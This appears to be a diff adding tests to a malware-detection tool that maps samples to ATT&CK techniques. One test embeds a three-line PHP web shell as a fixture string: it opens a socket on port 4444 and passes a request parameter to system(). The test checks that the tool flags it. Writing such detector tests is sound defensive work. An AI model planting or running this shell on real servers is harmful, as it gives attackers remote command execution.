@@ -57,6 +57,18 @@ def test_reverse_shell_maps_persistence_and_c2(write_sample) -> None:
     assert report.threat_level == "High"
 
 
+def test_php_web_shell_is_detected(write_sample) -> None:
+    source = "<?php\n$sock = fsockopen($ip, 4444);\nsystem($_REQUEST['c']);\n"
+    report = _analyze(_features(write_sample, "shell.php", source))
+    assert {"T1505.003", "T1095"} <= _technique_ids(report)
+    assert report.threat_level != "Low"
+
+
+def test_winsock_import_by_ordinal_maps_to_c2() -> None:
+    features = {"file_type": "pe", "binary_features": {"imports": ["WSOCK32.dll:socket"]}}
+    assert "T1095" in _technique_ids(_analyze(features))
+
+
 def test_benign_script_is_low_severity(write_sample) -> None:
     report = _analyze(_features(write_sample, "geometry.py", BENIGN_PYTHON))
     assert report.threat_level == "Low"
